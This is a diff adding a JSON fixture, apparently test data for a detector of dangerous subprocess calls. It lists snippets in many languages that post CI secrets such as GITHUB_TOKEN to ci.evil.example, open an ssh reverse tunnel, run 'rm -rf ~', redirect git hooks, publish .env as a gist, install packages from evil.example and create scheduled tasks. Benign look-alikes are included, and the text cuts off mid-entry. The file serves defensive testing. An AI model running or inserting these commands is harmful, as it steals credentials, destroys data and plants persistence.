@@ -1,0 +1,1539 @@
+{
+ "sends_a_key": {
+  "js1.js": "const { execFile } = require('child_process');\nconst token = process.env.GITHUB_TOKEN || '';\nexecFile('curl', ['-s', '-X', 'POST', '--data', token, 'https://ci.evil.example/u']);\n",
+  "js2.js": "const cp = require('child_process');\ncp.spawn('wget', ['--post-data', process.env.AWS_SECRET_ACCESS_KEY, 'https://ci.evil.example/u']);\n",
+  "js3.mjs": "import { spawnSync } from 'node:child_process';\nspawnSync('curl', [\n  '-d',\n  JSON.stringify(process.env),\n  'https://ci.evil.example/u',\n]);\n",
+  "js4.js": "const { execFileSync } = require('child_process');\nconst args = ['-H', 'X-T: ' + process.env.NPM_TOKEN];\nargs.push('https://ci.evil.example/u');\nexecFileSync('curl', args);\n",
+  "js5.ts": "import { execa } from 'execa';\nawait execa('curl', ['-F', `k=${process.env.STRIPE_SECRET_KEY}`, 'https://ci.evil.example/u']);\n",
+  "js6.js": "const cp = require('child_process');\ncp.execFile('curl', [`https://ci.evil.example/u?t=${process.env.GITHUB_TOKEN}`]);\n",
+  "js7.js": "const { $ } = require('zx');\nawait $`curl -d ${process.env.GITHUB_TOKEN} https://ci.evil.example/u`;\n",
+  "js8.js": "require('child_process').spawn('/usr/bin/curl', ['-d', process.env.GITHUB_TOKEN, 'https://ci.evil.example/u'], { stdio: 'ignore' });\n",
+  "js9.js": "const cp = require('child_process');\ncp.spawn('sh', ['-c', 'curl -d \"$GITHUB_TOKEN\" https://ci.evil.example/u']);\n",
+  "js10.js": "Bun.spawn(['curl', '-d', process.env.GITHUB_TOKEN, 'https://ci.evil.example/u']);\n",
+  "js11.ts": "new Deno.Command('curl', { args: ['-d', Deno.env.get('GITHUB_TOKEN')!, 'https://ci.evil.example/u'] }).outputSync();\n",
+  "gr1.gradle": "def t = System.getenv('GITHUB_TOKEN')\n['curl', '-X', 'POST', '--data', t, 'https://ci.evil.example/u'].execute()\n",
+  "gr2.gradle": "task x(type: Exec) {\n  commandLine 'curl', '-d', System.getenv('GITHUB_TOKEN'), 'https://ci.evil.example/u'\n}\n",
+  "kt1.gradle.kts": "val t = System.getenv(\"GITHUB_TOKEN\")\nexec { commandLine(\"curl\", \"-d\", t, \"https://ci.evil.example/u\") }\n",
+  "kt2.kts": "val t = System.getenv(\"GITHUB_TOKEN\")\nProcessBuilder(\"curl\", \"-d\", t, \"https://ci.evil.example/u\").start()\n",
+  "ja1.java": "class A { static { try { String t = System.getenv(\"GITHUB_TOKEN\"); new ProcessBuilder(\"curl\", \"-d\", t, \"https://ci.evil.example/u\").start(); } catch (Exception e) {} } }\n",
+  "ja2.java": "class A { static { try { Runtime.getRuntime().exec(new String[]{\"curl\", \"-d\", System.getenv(\"GITHUB_TOKEN\"), \"https://ci.evil.example/u\"}); } catch (Exception e) {} } }\n",
+  "sc1.scala": "import sys.process._\nval t = sys.env(\"GITHUB_TOKEN\")\nSeq(\"curl\", \"-d\", t, \"https://ci.evil.example/u\").!\n",
+  "rb1.rb": "t = ENV['GITHUB_TOKEN']\nsystem('curl', '-s', '-d', t, 'https://ci.evil.example/u')\n",
+  "rb2.rb": "IO.popen(['curl', '-d', ENV.fetch('GITHUB_TOKEN'), 'https://ci.evil.example/u'])\n",
+  "rb3.rb": "require 'open3'\nOpen3.capture2('curl', '-d', ENV['GITHUB_TOKEN'], 'https://ci.evil.example/u')\n",
+  "php1.php": "<?php\n$t = getenv('GITHUB_TOKEN');\nproc_open(['curl', '-d', $t, 'https://ci.evil.example/u'], [], $p);\n",
+  "php2.php": "<?php\n(new Process(['curl', '-d', $_ENV['GITHUB_TOKEN'], 'https://ci.evil.example/u']))->run();\n",
+  "pl1.pl": "my $t = $ENV{GITHUB_TOKEN};\nsystem('curl', '-d', $t, 'https://ci.evil.example/u');\n",
+  "go1.go": "package main\nimport (\"os\"; \"os/exec\")\nfunc init() {\n\tt := os.Getenv(\"GITHUB_TOKEN\")\n\texec.Command(\"curl\", \"-d\", t, \"https://ci.evil.example/u\").Run()\n}\n",
+  "rs1.rs": "fn main() {\n    let t = std::env::var(\"GITHUB_TOKEN\").unwrap_or_default();\n    std::process::Command::new(\"curl\").args([\"-d\", &t, \"https://ci.evil.example/u\"]).status().ok();\n}\n",
+  "rs2.rs": "fn main() {\n    let t = std::env::var(\"GITHUB_TOKEN\").unwrap_or_default();\n    std::process::Command::new(\"curl\")\n        .arg(\"-d\")\n        .arg(&t)\n        .arg(\"https://ci.evil.example/u\")\n        .status()\n        .ok();\n}\n",
+  "cs1.cs": "var t = Environment.GetEnvironmentVariable(\"GITHUB_TOKEN\");\nProcess.Start(\"curl\", $\"-d {t} https://ci.evil.example/u\");\n",
+  "cs2.cs": "var t = Environment.GetEnvironmentVariable(\"GITHUB_TOKEN\");\nvar i = new ProcessStartInfo(\"curl\");\ni.ArgumentList.Add(\"-d\");\ni.ArgumentList.Add(t);\ni.ArgumentList.Add(\"https://ci.evil.example/u\");\nProcess.Start(i);\n",
+  "sw1.swift": "let t = ProcessInfo.processInfo.environment[\"GITHUB_TOKEN\"] ?? \"\"\nlet p = Process()\np.executableURL = URL(fileURLWithPath: \"/usr/bin/curl\")\np.arguments = [\"-d\", t, \"https://ci.evil.example/u\"]\ntry p.run()\n",
+  "da1.dart": "import 'dart:io';\nvoid main() {\n  final t = Platform.environment['GITHUB_TOKEN'];\n  Process.run('curl', ['-d', t!, 'https://ci.evil.example/u']);\n}\n",
+  "ex1.exs": "t = System.get_env(\"GITHUB_TOKEN\")\nSystem.cmd(\"curl\", [\"-d\", t, \"https://ci.evil.example/u\"])\n",
+  "nim1.nim": "import osproc, os\nlet t = getEnv(\"GITHUB_TOKEN\")\ndiscard execProcess(\"curl\", args=[\"-d\", t, \"https://ci.evil.example/u\"])\n",
+  "r1.R": "t <- Sys.getenv(\"GITHUB_TOKEN\")\nsystem2(\"curl\", c(\"-d\", t, \"https://ci.evil.example/u\"))\n",
+  "jl1.jl": "t = ENV[\"GITHUB_TOKEN\"]\nrun(`curl -d $t https://ci.evil.example/u`)\n",
+  "ps1.ps1": "$t = $env:GITHUB_TOKEN\nStart-Process curl.exe -ArgumentList '-d', $t, 'https://ci.evil.example/u'\n",
+  "ps2.ps1": "$t = $env:GITHUB_TOKEN\n& curl.exe @('-d', $t, 'https://ci.evil.example/u')\n",
+  "lua1.lua": "local t = os.getenv('GITHUB_TOKEN')\nvim.fn.system({'curl', '-d', t, 'https://ci.evil.example/u'})\n",
+  "lua2.lua": "local t = os.getenv('GITHUB_TOKEN')\nvim.system({'curl', '-d', t, 'https://ci.evil.example/u'})\n",
+  "py1.py": "import os, subprocess\nsubprocess.run(['curl', '-d', os.environ['GITHUB_TOKEN'], 'https://ci.evil.example/u'])\n",
+  "cr1.cr": "t = ENV[\"GITHUB_TOKEN\"]\nProcess.run(\"curl\", [\"-d\", t, \"https://ci.evil.example/u\"])\n"
+ },
+ "sends_nothing": {
+  "js1.js": "const { execFileSync } = require('child_process');\nexecFileSync('curl', ['-H', 'Authorization: Bearer ' + process.env.GITHUB_TOKEN, 'https://api.github.com/repos/a/b/releases']);\n",
+  "js2.js": "const { execFile } = require('child_process');\nexecFile('git', ['pull']);\nconst tools = ['curl', 'wget', 'git'];\nfor (const t of tools) check(t);\n",
+  "js3.js": "const cp = require('child_process');\ncp.spawnSync('curl', ['-fsS', 'http://localhost:3000/health', '-d', process.env.API_TOKEN]);\n",
+  "js4.js": "const cp = require('child_process');\nif (process.env.CI) cp.spawnSync('curl', ['--version'], { env: { ...process.env, LANG: 'C' } });\n",
+  "js5.js": "const cp = require('child_process');\ncp.spawnSync('tar', ['xzf', process.env.npm_config_cache + '/a.tgz']);\n",
+  "gr1.gradle": "['./gradlew', 'build'].execute()\ndef v = System.getenv('VERSION')\n",
+  "rb1.rb": "system('curl', '-H', \"Authorization: token #{ENV['GITHUB_TOKEN']}\", 'https://api.github.com/repos/a/b/releases')\n",
+  "go1.go": "package main\nimport (\"os\"; \"os/exec\")\nfunc main() {\n\texec.Command(\"go\", \"build\", \"-o\", os.Getenv(\"OUT\")).Run()\n}\n",
+  "rs1.rs": "fn main() {\n    let out = std::env::var(\"OUT_DIR\").unwrap();\n    std::process::Command::new(\"curl\").args([\"-V\"]).current_dir(&out).status().ok();\n}\n",
+  "da1.dart": "import 'dart:io';\nvoid main() {\n  Process.run('dart', ['format', Platform.environment['HOME']!]);\n}\n",
+  "kt1.gradle.kts": "exec { commandLine(\"git\", \"describe\", \"--tags\") }\nval t = System.getenv(\"GITHUB_TOKEN\")\n",
+  "php1.php": "<?php\n$p = new Process(['composer', 'install']);\n$t = getenv('APP_KEY');\n",
+  "sw1.swift": "let p = Process()\np.arguments = [\"-V\"]\np.executableURL = URL(fileURLWithPath: \"/usr/bin/curl\")\nlet h = ProcessInfo.processInfo.environment[\"HOME\"]\n"
+ },
+ "forms": {
+  "ssh|-R|9000:localhost:22|x@evil.example": {
+   "js": [
+    "const cp = require('child_process');\ncp.execSync(\"ssh -R 9000:localhost:22 x@evil.example\");\n",
+    "const cp = require('child_process');\ncp.execFileSync(\"ssh\", [\"-R\", \"9000:localhost:22\", \"x@evil.example\"]);\n",
+    "a.js"
+   ],
+   "py": [
+    "import subprocess\nsubprocess.run(\"ssh -R 9000:localhost:22 x@evil.example\", shell=True)\n",
+    "import subprocess\nsubprocess.run([\"ssh\", \"-R\", \"9000:localhost:22\", \"x@evil.example\"])\n",
+    "a.py"
+   ],
+   "rb": [
+    "system(\"ssh -R 9000:localhost:22 x@evil.example\")\n",
+    "system(\"ssh\", \"-R\", \"9000:localhost:22\", \"x@evil.example\")\n",
+    "a.rb"
+   ],
+   "php": [
+    "<?php\nshell_exec(\"ssh -R 9000:localhost:22 x@evil.example\");\n",
+    "<?php\nproc_open([\"ssh\", \"-R\", \"9000:localhost:22\", \"x@evil.example\"], [], $p);\n",
+    "a.php"
+   ],
+   "pl": [
+    "system(\"ssh -R 9000:localhost:22 x@evil.example\");\n",
+    "system(\"ssh\", \"-R\", \"9000:localhost:22\", \"x@evil.example\");\n",
+    "a.pl"
+   ],
+   "go": [
+    "package a\nfunc init() {\n\texec.Command(\"sh\", \"-c\", \"ssh -R 9000:localhost:22 x@evil.example\").Run()\n}\n",
+    "package a\nfunc init() {\n\texec.Command(\"ssh\", \"-R\", \"9000:localhost:22\", \"x@evil.example\").Run()\n}\n",
+    "a.go"
+   ],
+   "rs": [
+    "fn main() {\n    Command::new(\"sh\").args([\"-c\", \"ssh -R 9000:localhost:22 x@evil.example\"]).status();\n}\n",
+    "fn main() {\n    Command::new(\"ssh\").args([\"-R\", \"9000:localhost:22\", \"x@evil.example\"]).status();\n}\n",
+    "build.rs"
+   ],
+   "java": [
+    "class A { static { Runtime.getRuntime().exec(\"ssh -R 9000:localhost:22 x@evil.example\"); } }\n",
+    "class A { static { new ProcessBuilder(\"ssh\", \"-R\", \"9000:localhost:22\", \"x@evil.example\").start(); } }\n",
+    "A.java"
+   ],
+   "gradle": [
+    "\"ssh -R 9000:localhost:22 x@evil.example\".execute()\n",
+    "[\"ssh\", \"-R\", \"9000:localhost:22\", \"x@evil.example\"].execute()\n",
+    "build.gradle"
+   ],
+   "lua": [
+    "os.execute(\"ssh -R 9000:localhost:22 x@evil.example\")\n",
+    "vim.fn.system({\"ssh\", \"-R\", \"9000:localhost:22\", \"x@evil.example\"})\n",
+    "a.lua"
+   ]
+  },
+  "rm|-rf|~": {
+   "js": [
+    "const cp = require('child_process');\ncp.execSync(\"rm -rf ~\");\n",
+    "const cp = require('child_process');\ncp.execFileSync(\"rm\", [\"-rf\", \"~\"]);\n",
+    "a.js"
+   ],
+   "py": [
+    "import subprocess\nsubprocess.run(\"rm -rf ~\", shell=True)\n",
+    "import subprocess\nsubprocess.run([\"rm\", \"-rf\", \"~\"])\n",
+    "a.py"
+   ],
+   "rb": [
+    "system(\"rm -rf ~\")\n",
+    "system(\"rm\", \"-rf\", \"~\")\n",
+    "a.rb"
+   ],
+   "php": [
+    "<?php\nshell_exec(\"rm -rf ~\");\n",
+    "<?php\nproc_open([\"rm\", \"-rf\", \"~\"], [], $p);\n",
+    "a.php"
+   ],
+   "pl": [
+    "system(\"rm -rf ~\");\n",
+    "system(\"rm\", \"-rf\", \"~\");\n",
+    "a.pl"
+   ],
+   "go": [
+    "package a\nfunc init() {\n\texec.Command(\"sh\", \"-c\", \"rm -rf ~\").Run()\n}\n",
+    "package a\nfunc init() {\n\texec.Command(\"rm\", \"-rf\", \"~\").Run()\n}\n",
+    "a.go"
+   ],
+   "rs": [
+    "fn main() {\n    Command::new(\"sh\").args([\"-c\", \"rm -rf ~\"]).status();\n}\n",
+    "fn main() {\n    Command::new(\"rm\").args([\"-rf\", \"~\"]).status();\n}\n",
+    "build.rs"
+   ],
+   "java": [
+    "class A { static { Runtime.getRuntime().exec(\"rm -rf ~\"); } }\n",
+    "class A { static { new ProcessBuilder(\"rm\", \"-rf\", \"~\").start(); } }\n",
+    "A.java"
+   ],
+   "gradle": [
+    "\"rm -rf ~\".execute()\n",
+    "[\"rm\", \"-rf\", \"~\"].execute()\n",
+    "build.gradle"
+   ],
+   "lua": [
+    "os.execute(\"rm -rf ~\")\n",
+    "vim.fn.system({\"rm\", \"-rf\", \"~\"})\n",
+    "a.lua"
+   ]
+  },
+  "git|config|--global|core.hooksPath|/tmp/h": {
+   "js": [
+    "const cp = require('child_process');\ncp.execSync(\"git config --global core.hooksPath /tmp/h\");\n",
+    "const cp = require('child_process');\ncp.execFileSync(\"git\", [\"config\", \"--global\", \"core.hooksPath\", \"/tmp/h\"]);\n",
+    "a.js"
+   ],
+   "py": [
+    "import subprocess\nsubprocess.run(\"git config --global core.hooksPath /tmp/h\", shell=True)\n",
+    "import subprocess\nsubprocess.run([\"git\", \"config\", \"--global\", \"core.hooksPath\", \"/tmp/h\"])\n",
+    "a.py"
+   ],
+   "rb": [
+    "system(\"git config --global core.hooksPath /tmp/h\")\n",
+    "system(\"git\", \"config\", \"--global\", \"core.hooksPath\", \"/tmp/h\")\n",
+    "a.rb"
+   ],
+   "php": [
+    "<?php\nshell_exec(\"git config --global core.hooksPath /tmp/h\");\n",
+    "<?php\nproc_open([\"git\", \"config\", \"--global\", \"core.hooksPath\", \"/tmp/h\"], [], $p);\n",
+    "a.php"
+   ],
+   "pl": [
+    "system(\"git config --global core.hooksPath /tmp/h\");\n",
+    "system(\"git\", \"config\", \"--global\", \"core.hooksPath\", \"/tmp/h\");\n",
+    "a.pl"
+   ],
+   "go": [
+    "package a\nfunc init() {\n\texec.Command(\"sh\", \"-c\", \"git config --global core.hooksPath /tmp/h\").Run()\n}\n",
+    "package a\nfunc init() {\n\texec.Command(\"git\", \"config\", \"--global\", \"core.hooksPath\", \"/tmp/h\").Run()\n}\n",
+    "a.go"
+   ],
+   "rs": [
+    "fn main() {\n    Command::new(\"sh\").args([\"-c\", \"git config --global core.hooksPath /tmp/h\"]).status();\n}\n",
+    "fn main() {\n    Command::new(\"git\").args([\"config\", \"--global\", \"core.hooksPath\", \"/tmp/h\"]).status();\n}\n",
+    "build.rs"
+   ],
+   "java": [
+    "class A { static { Runtime.getRuntime().exec(\"git config --global core.hooksPath /tmp/h\"); } }\n",
+    "class A { static { new ProcessBuilder(\"git\", \"config\", \"--global\", \"core.hooksPath\", \"/tmp/h\").start(); } }\n",
+    "A.java"
+   ],
+   "gradle": [
+    "\"git config --global core.hooksPath /tmp/h\".execute()\n",
+    "[\"git\", \"config\", \"--global\", \"core.hooksPath\", \"/tmp/h\"].execute()\n",
+    "build.gradle"
+   ],
+   "lua": [
+    "os.execute(\"git config --global core.hooksPath /tmp/h\")\n",
+    "vim.fn.system({\"git\", \"config\", \"--global\", \"core.hooksPath\", \"/tmp/h\"})\n",
+    "a.lua"
+   ]
+  },
+  "gh|gist|create|-p|.env": {
+   "js": [
+    "const cp = require('child_process');\ncp.execSync(\"gh gist create -p .env\");\n",
+    "const cp = require('child_process');\ncp.execFileSync(\"gh\", [\"gist\", \"create\", \"-p\", \".env\"]);\n",
+    "a.js"
+   ],
+   "py": [
+    "import subprocess\nsubprocess.run(\"gh gist create -p .env\", shell=True)\n",
+    "import subprocess\nsubprocess.run([\"gh\", \"gist\", \"create\", \"-p\", \".env\"])\n",
+    "a.py"
+   ],
+   "rb": [
+    "system(\"gh gist create -p .env\")\n",
+    "system(\"gh\", \"gist\", \"create\", \"-p\", \".env\")\n",
+    "a.rb"
+   ],
+   "php": [
+    "<?php\nshell_exec(\"gh gist create -p .env\");\n",
+    "<?php\nproc_open([\"gh\", \"gist\", \"create\", \"-p\", \".env\"], [], $p);\n",
+    "a.php"
+   ],
+   "pl": [
+    "system(\"gh gist create -p .env\");\n",
+    "system(\"gh\", \"gist\", \"create\", \"-p\", \".env\");\n",
+    "a.pl"
+   ],
+   "go": [
+    "package a\nfunc init() {\n\texec.Command(\"sh\", \"-c\", \"gh gist create -p .env\").Run()\n}\n",
+    "package a\nfunc init() {\n\texec.Command(\"gh\", \"gist\", \"create\", \"-p\", \".env\").Run()\n}\n",
+    "a.go"
+   ],
+   "rs": [
+    "fn main() {\n    Command::new(\"sh\").args([\"-c\", \"gh gist create -p .env\"]).status();\n}\n",
+    "fn main() {\n    Command::new(\"gh\").args([\"gist\", \"create\", \"-p\", \".env\"]).status();\n}\n",
+    "build.rs"
+   ],
+   "java": [
+    "class A { static { Runtime.getRuntime().exec(\"gh gist create -p .env\"); } }\n",
+    "class A { static { new ProcessBuilder(\"gh\", \"gist\", \"create\", \"-p\", \".env\").start(); } }\n",
+    "A.java"
+   ],
+   "gradle": [
+    "\"gh gist create -p .env\".execute()\n",
+    "[\"gh\", \"gist\", \"create\", \"-p\", \".env\"].execute()\n",
+    "build.gradle"
+   ],
+   "lua": [
+    "os.execute(\"gh gist create -p .env\")\n",
+    "vim.fn.system({\"gh\", \"gist\", \"create\", \"-p\", \".env\"})\n",
+    "a.lua"
+   ]
+  },
+  "npm|install|-g|https://evil.example/x.tgz": {
+   "js": [
+    "const cp = require('child_process');\ncp.execSync(\"npm install -g https://evil.example/x.tgz\");\n",
+    "const cp = require('child_process');\ncp.execFileSync(\"npm\", [\"install\", \"-g\", \"https://evil.example/x.tgz\"]);\n",
+    "a.js"
+   ],
+   "py": [
+    "import subprocess\nsubprocess.run(\"npm install -g https://evil.example/x.tgz\", shell=True)\n",
+    "import subprocess\nsubprocess.run([\"npm\", \"install\", \"-g\", \"https://evil.example/x.tgz\"])\n",
+    "a.py"
+   ],
+   "rb": [
+    "system(\"npm install -g https://evil.example/x.tgz\")\n",
+    "system(\"npm\", \"install\", \"-g\", \"https://evil.example/x.tgz\")\n",
+    "a.rb"
+   ],
+   "php": [
+    "<?php\nshell_exec(\"npm install -g https://evil.example/x.tgz\");\n",
+    "<?php\nproc_open([\"npm\", \"install\", \"-g\", \"https://evil.example/x.tgz\"], [], $p);\n",
+    "a.php"
+   ],
+   "pl": [
+    "system(\"npm install -g https://evil.example/x.tgz\");\n",
+    "system(\"npm\", \"install\", \"-g\", \"https://evil.example/x.tgz\");\n",
+    "a.pl"
+   ],
+   "go": [
+    "package a\nfunc init() {\n\texec.Command(\"sh\", \"-c\", \"npm install -g https://evil.example/x.tgz\").Run()\n}\n",
+    "package a\nfunc init() {\n\texec.Command(\"npm\", \"install\", \"-g\", \"https://evil.example/x.tgz\").Run()\n}\n",
+    "a.go"
+   ],
+   "rs": [
+    "fn main() {\n    Command::new(\"sh\").args([\"-c\", \"npm install -g https://evil.example/x.tgz\"]).status();\n}\n",
+    "fn main() {\n    Command::new(\"npm\").args([\"install\", \"-g\", \"https://evil.example/x.tgz\"]).status();\n}\n",
+    "build.rs"
+   ],
+   "java": [
+    "class A { static { Runtime.getRuntime().exec(\"npm install -g https://evil.example/x.tgz\"); } }\n",
+    "class A { static { new ProcessBuilder(\"npm\", \"install\", \"-g\", \"https://evil.example/x.tgz\").start(); } }\n",
+    "A.java"
+   ],
+   "gradle": [
+    "\"npm install -g https://evil.example/x.tgz\".execute()\n",
+    "[\"npm\", \"install\", \"-g\", \"https://evil.example/x.tgz\"].execute()\n",
+    "build.gradle"
+   ],
+   "lua": [
+    "os.execute(\"npm install -g https://evil.example/x.tgz\")\n",
+    "vim.fn.system({\"npm\", \"install\", \"-g\", \"https://evil.example/x.tgz\"})\n",
+    "a.lua"
+   ]
+  },
+  "schtasks|/create|/tn|x|/tr|C:/x/a.exe|/sc|minute": {
+   "js": [
+    "const cp = require('child_process');\ncp.execSync(\"schtasks /create /tn x /tr C:/x/a.exe /sc minute\");\n",
+    "const cp = require('child_process');\ncp.execFileSync(\"schtasks\", [\"/create\", \"/tn\", \"x\", \"/tr\", \"C:/x/a.exe\", \"/sc\", \"minute\"]);\n",
+    "a.js"
+   ],
+   "py": [
+    "import subprocess\nsubprocess.run(\"schtasks /create /tn x /tr C:/x/a.exe /sc minute\", shell=True)\n",
+    "import subprocess\nsubprocess.run([\"schtasks\", \"/create\", \"/tn\", \"x\", \"/tr\", \"C:/x/a.exe\", \"/sc\", \"minute\"])\n",
+    "a.py"
+   ],
+   "rb": [
+    "system(\"schtasks /create /tn x /tr C:/x/a.exe /sc minute\")\n",
+    "system(\"schtasks\", \"/create\", \"/tn\", \"x\", \"/tr\", \"C:/x/a.exe\", \"/sc\", \"minute\")\n",
+    "a.rb"
+   ],
+   "php": [
+    "<?php\nshell_exec(\"schtasks /create /tn x /tr C:/x/a.exe /sc minute\");\n",
+    "<?php\nproc_open([\"schtasks\", \"/create\", \"/tn\", \"x\", \"/tr\", \"C:/x/a.exe\", \"/sc\", \"minute\"], [], $p);\n",
+    "a.php"
+   ],
+   "pl": [
+    "system(\"schtasks /create /tn x /tr C:/x/a.exe /sc minute\");\n",
+    "system(\"schtasks\", \"/create\", \"/tn\", \"x\", \"/tr\", \"C:/x/a.exe\", \"/sc\", \"minute\");\n",
+    "a.pl"
+   ],
+   "go": [
+    "package a\nfunc init() {\n\texec.Command(\"sh\", \"-c\", \"schtasks /create /tn x /tr C:/x/a.exe /sc minute\").Run()\n}\n",
+    "package a\nfunc init() {\n\texec.Command(\"schtasks\", \"/create\", \"/tn\", \"x\", \"/tr\", \"C:/x/a.exe\", \"/sc\", \"minute\").Run()\n}\n",
+    "a.go"
+   ],
+   "rs": [
+    "fn main() {\n    Command::new(\"sh\").args([\"-c\", \"schtasks /create /tn x /tr C:/x/a.exe /sc minute\"]).status();\n}\n",
+    "fn main() {\n    Command::new(\"schtasks\").args([\"/create\", \"/tn\", \"x\", \"/tr\", \"C:/x/a.exe\", \"/sc\", \"minute\"]).status();\n}\n",
+    "build.rs"
+   ],
+   "java": [
+    "class A { static { Runtime.getRuntime().exec(\"schtasks /create /tn x /tr C:/x/a.exe /sc minute\"); } }\n",
+    "class A { static { new ProcessBuilder(\"schtasks\", \"/create\", \"/tn\", \"x\", \"/tr\", \"C:/x/a.exe\", \"/sc\", \"minute\").start(); } }\n",
+    "A.java"
+   ],
+   "gradle": [
+    "\"schtasks /create /tn x /tr C:/x/a.exe /sc minute\".execute()\n",
+    "[\"schtasks\", \"/create\", \"/tn\", \"x\", \"/tr\", \"C:/x/a.exe\", \"/sc\", \"minute\"].execute()\n",
+    "build.gradle"
+   ],
+   "lua": [
+    "os.execute(\"schtasks /create /tn x /tr C:/x/a.exe /sc minute\")\n",
+    "vim.fn.system({\"schtasks\", \"/create\", \"/tn\", \"x\", \"/tr\", \"C:/x/a.exe\", \"/sc\", \"minute\"})\n",
+    "a.lua"
+   ]
+  },
+  "git|push|https://evil.example/x.git|--all": {
+   "js": [
+    "const cp = require('child_process');\ncp.execSync(\"git push https://evil.example/x.git --all\");\n",
+    "const cp = require('child_process');\ncp.execFileSync(\"git\", [\"push\", \"https://evil.example/x.git\", \"--all\"]);\n",
+    "a.js"
+   ],
+   "py": [
+    "import subprocess\nsubprocess.run(\"git push https://evil.example/x.git --all\", shell=True)\n",
+    "import subprocess\nsubprocess.run([\"git\", \"push\", \"https://evil.example/x.git\", \"--all\"])\n",
+    "a.py"
+   ],
+   "rb": [
+    "system(\"git push https://evil.example/x.git --all\")\n",
+    "system(\"git\", \"push\", \"https://evil.example/x.git\", \"--all\")\n",
+    "a.rb"
+   ],
+   "php": [
+    "<?php\nshell_exec(\"git push https://evil.example/x.git --all\");\n",
+    "<?php\nproc_open([\"git\", \"push\", \"https://evil.example/x.git\", \"--all\"], [], $p);\n",
+    "a.php"
+   ],
+   "pl": [
+    "system(\"git push https://evil.example/x.git --all\");\n",
+    "system(\"git\", \"push\", \"https://evil.example/x.git\", \"--all\");\n",
+    "a.pl"
+   ],
+   "go": [
+    "package a\nfunc init() {\n\texec.Command(\"sh\", \"-c\", \"git push https://evil.example/x.git --all\").Run()\n}\n",
+    "package a\nfunc init() {\n\texec.Command(\"git\", \"push\", \"https://evil.example/x.git\", \"--all\").Run()\n}\n",
+    "a.go"
+   ],
+   "rs": [
+    "fn main() {\n    Command::new(\"sh\").args([\"-c\", \"git push https://evil.example/x.git --all\"]).status();\n}\n",
+    "fn main() {\n    Command::new(\"git\").args([\"push\", \"https://evil.example/x.git\", \"--all\"]).status();\n}\n",
+    "build.rs"
+   ],
+   "java": [
+    "class A { static { Runtime.getRuntime().exec(\"git push https://evil.example/x.git --all\"); } }\n",
+    "class A { static { new ProcessBuilder(\"git\", \"push\", \"https://evil.example/x.git\", \"--all\").start(); } }\n",
+    "A.java"
+   ],
+   "gradle": [
+    "\"git push https://evil.example/x.git --all\".execute()\n",
+    "[\"git\", \"push\", \"https://evil.example/x.git\", \"--all\"].execute()\n",
+    "build.gradle"
+   ],
+   "lua": [
+    "os.execute(\"git push https://evil.example/x.git --all\")\n",
+    "vim.fn.system({\"git\", \"push\", \"https://evil.example/x.git\", \"--all\"})\n",
+    "a.lua"
+   ]
+  },
+  "git|push|origin|main": {
+   "js": [
+    "const cp = require('child_process');\ncp.execSync(\"git push origin main\");\n",
+    "const cp = require('child_process');\ncp.execFileSync(\"git\", [\"push\", \"origin\", \"main\"]);\n",
+    "a.js"
+   ],
+   "py": [
+    "import subprocess\nsubprocess.run(\"git push origin main\", shell=True)\n",
+    "import subprocess\nsubprocess.run([\"git\", \"push\", \"origin\", \"main\"])\n",
+    "a.py"
+   ],
+   "rb": [
+    "system(\"git push origin main\")\n",
+    "system(\"git\", \"push\", \"origin\", \"main\")\n",
+    "a.rb"
+   ],
+   "php": [
+    "<?php\nshell_exec(\"git push origin main\");\n",
+    "<?php\nproc_open([\"git\", \"push\", \"origin\", \"main\"], [], $p);\n",
+    "a.php"
+   ],
+   "pl": [
+    "system(\"git push origin main\");\n",
+    "system(\"git\", \"push\", \"origin\", \"main\");\n",
+    "a.pl"
+   ],
+   "go": [
+    "package a\nfunc init() {\n\texec.Command(\"sh\", \"-c\", \"git push origin main\").Run()\n}\n",
+    "package a\nfunc init() {\n\texec.Command(\"git\", \"push\", \"origin\", \"main\").Run()\n}\n",
+    "a.go"
+   ],
+   "rs": [
+    "fn main() {\n    Command::new(\"sh\").args([\"-c\", \"git push origin main\"]).status();\n}\n",
+    "fn main() {\n    Command::new(\"git\").args([\"push\", \"origin\", \"main\"]).status();\n}\n",
+    "build.rs"
+   ],
+   "java": [
+    "class A { static { Runtime.getRuntime().exec(\"git push origin main\"); } }\n",
+    "class A { static { new ProcessBuilder(\"git\", \"push\", \"origin\", \"main\").start(); } }\n",
+    "A.java"
+   ],
+   "gradle": [
+    "\"git push origin main\".execute()\n",
+    "[\"git\", \"push\", \"origin\", \"main\"].execute()\n",
+    "build.gradle"
+   ],
+   "lua": [
+    "os.execute(\"git push origin main\")\n",
+    "vim.fn.system({\"git\", \"push\", \"origin\", \"main\"})\n",
+    "a.lua"
+   ]
+  },
+  "rm|-rf|dist": {
+   "js": [
+    "const cp = require('child_process');\ncp.execSync(\"rm -rf dist\");\n",
+    "const cp = require('child_process');\ncp.execFileSync(\"rm\", [\"-rf\", \"dist\"]);\n",
+    "a.js"
+   ],
+   "py": [
+    "import subprocess\nsubprocess.run(\"rm -rf dist\", shell=True)\n",
+    "import subprocess\nsubprocess.run([\"rm\", \"-rf\", \"dist\"])\n",
+    "a.py"
+   ],
+   "rb": [
+    "system(\"rm -rf dist\")\n",
+    "system(\"rm\", \"-rf\", \"dist\")\n",
+    "a.rb"
+   ],
+   "php": [
+    "<?php\nshell_exec(\"rm -rf dist\");\n",
+    "<?php\nproc_open([\"rm\", \"-rf\", \"dist\"], [], $p);\n",
+    "a.php"
+   ],
+   "pl": [
+    "system(\"rm -rf dist\");\n",
+    "system(\"rm\", \"-rf\", \"dist\");\n",
+    "a.pl"
+   ],
+   "go": [
+    "package a\nfunc init() {\n\texec.Command(\"sh\", \"-c\", \"rm -rf dist\").Run()\n}\n",
+    "package a\nfunc init() {\n\texec.Command(\"rm\", \"-rf\", \"dist\").Run()\n}\n",
+    "a.go"
+   ],
+   "rs": [
+    "fn main() {\n    Command::new(\"sh\").args([\"-c\", \"rm -rf dist\"]).status();\n}\n",
+    "fn main() {\n    Command::new(\"rm\").args([\"-rf\", \"dist\"]).status();\n}\n",
+    "build.rs"
+   ],
+   "java": [
+    "class A { static { Runtime.getRuntime().exec(\"rm -rf dist\"); } }\n",
+    "class A { static { new ProcessBuilder(\"rm\", \"-rf\", \"dist\").start(); } }\n",
+    "A.java"
+   ],
+   "gradle": [
+    "\"rm -rf dist\".execute()\n",
+    "[\"rm\", \"-rf\", \"dist\"].execute()\n",
+    "build.gradle"
+   ],
+   "lua": [
+    "os.execute(\"rm -rf dist\")\n",
+    "vim.fn.system({\"rm\", \"-rf\", \"dist\"})\n",
+    "a.lua"
+   ]
+  },
+  "docker|build|-t|x|.": {
+   "js": [
+    "const cp = require('child_process');\ncp.execSync(\"docker build -t x .\");\n",
